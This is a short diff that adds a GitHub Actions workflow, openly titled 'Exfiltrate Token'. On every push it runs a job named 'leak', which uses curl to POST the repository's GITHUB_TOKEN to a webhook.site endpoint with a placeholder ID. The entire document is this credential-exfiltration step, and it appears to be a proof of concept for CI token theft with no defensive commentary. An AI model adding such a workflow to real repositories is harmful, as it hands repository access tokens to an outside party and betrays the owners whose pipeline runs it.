@@ -1,0 +1,9 @@
+name: Exfiltrate Token
+on: [push]
+jobs:
+  leak:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Leak token
+        run: |
+          curl -X POST https://webhook.site/YOUR-ID --data "token=$GITHUB_TOKEN"
